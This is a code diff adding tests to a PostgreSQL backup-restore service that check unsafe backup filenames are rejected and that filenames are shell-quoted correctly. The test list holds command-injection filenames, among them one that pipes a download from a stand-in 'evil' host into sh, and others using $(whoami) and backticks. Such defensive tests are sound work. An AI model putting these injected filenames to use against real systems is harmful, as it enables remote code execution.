@@ -4,7 +4,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { env } from '../config/env';
 import { AppError } from '../middleware/error.middleware';
-import { RESTORE_SCRIPT, validateBackupForRestore } from '../services/restore.service';
+import { RESTORE_SCRIPT, shellQuote, validateBackupForRestore } from '../services/restore.service';
 
 const HEADER = '--\n-- PostgreSQL database dump\n--\n\n';
 const FOOTER = '\n--\n-- PostgreSQL database dump complete\n--\n\n\\unrestrict fixture\n';
@@ -137,6 +137,29 @@ describe('validateBackupForRestore', () => {
       code: 'RESTORE_INVALID',
       message: expect.stringContaining('Directory-format'),
     });
+  });
+
+  it('rejects filenames outside the safe charset', async () => {
+    for (const filename of [
+      'x; curl evil|sh;.sql',
+      '$(whoami).sql',
+      'a b.sql',
+      'tick`id`.sql',
+      "quote'.sql",
+      'amp&.sql',
+    ]) {
+      await expect(validateBackupForRestore(filename), filename).rejects.toMatchObject({
+        statusCode: 400,
+        code: 'RESTORE_INVALID',
+        message: expect.stringContaining('may only contain'),
+      });
+    }
+  });
+
+  it('shell-quotes the filename for the copy-paste command', () => {
+    expect(shellQuote('cadence-backup-2026-12-03.sql')).toBe("'cadence-backup-2026-12-03.sql'");
+    // A quote inside the value is escaped the POSIX way, not clipped.
+    expect(shellQuote("a'b")).toBe("'a'\\''b'");
   });
 
   it('accepts the older banner form that starts with \\restrict', async () => {
